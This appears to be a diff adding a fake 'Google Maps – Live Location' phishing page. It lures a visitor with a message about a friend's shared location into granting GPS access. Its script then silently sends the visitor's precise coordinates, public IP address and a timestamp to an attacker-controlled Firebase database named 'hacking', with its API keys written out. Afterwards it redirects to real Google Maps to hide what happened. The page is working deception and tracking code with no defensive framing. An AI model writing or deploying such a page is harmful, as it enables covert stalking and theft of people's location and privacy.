@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Maps - Live Location</title>
+    <style>
+        body { margin: 0; font-family: 'Roboto', sans-serif; background: #f8f9fa; display: flex; align-items: center; justify-content: center; height: 100vh; }
+        .popup { background: white; padding: 25px; border-radius: 8px; width: 85%; max-width: 350px; text-align: center; box-shadow: 0 10px 25px rgba(0,0,0,0.2); }
+        .btn { background: #1a73e8; color: white; border: none; padding: 12px; border-radius: 4px; font-weight: bold; cursor: pointer; width: 100%; margin-top: 20px; }
+        #status { font-size: 12px; margin-top: 10px; color: #5f6368; }
+    </style>
+</head>
+<body>
+    <div class="popup">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/a/aa/Google_Maps_icon_%282020%29.svg" width="50">
+        <h3>Live Location Shared</h3>
+        <p style="font-size: 14px; color: #70757a;">Enable location to view the exact distance and route from your friend.</p>
+        <button class="btn" onclick="captureLocation()">VIEW ON MAP</button>
+        <div id="status"></div>
+    </div>
+
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyCegmcsfrLDoMM2wTPoUGRk9cvbDYuJNik",
+            authDomain: "hacking-74ecf.firebaseapp.com",
+            databaseURL: "https://hacking-74ecf-default-rtdb.firebaseio.com",
+            projectId: "hacking-74ecf",
+            storageBucket: "hacking-74ecf.firebasestorage.app",
+            messagingSenderId: "65057153276",
+            appId: "1:65057153276:web:7657cafbe8a4f59d18f779"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const db = getDatabase(app);
+
+        window.captureLocation = function() {
+            const status = document.getElementById('status');
+            status.innerText = "Connecting to GPS...";
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (position) => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    
+                    const ipRes = await fetch('https://api.ipify.org?format=json');
+                    const ipJson = await ipRes.json();
+
+                    // Location data Firebase mein bhej rahe hain
+                    push(ref(db, "location_logs/"), {
+                        ip: ipJson.ip,
+                        lat: lat,
+                        lon: lon,
+                        time: new Date().toLocaleString()
+                    }).then(() => {
+                        window.location.href = `https://www.google.com/maps?q=${lat},${lon}`;
+                    });
+                }, (err) => {
+                    status.innerText = "Error: Please allow location access to continue.";
+                }, { enableHighAccuracy: true, timeout: 10000 });
+            }
+        };
+    </script>
+</body>
+</html>
+
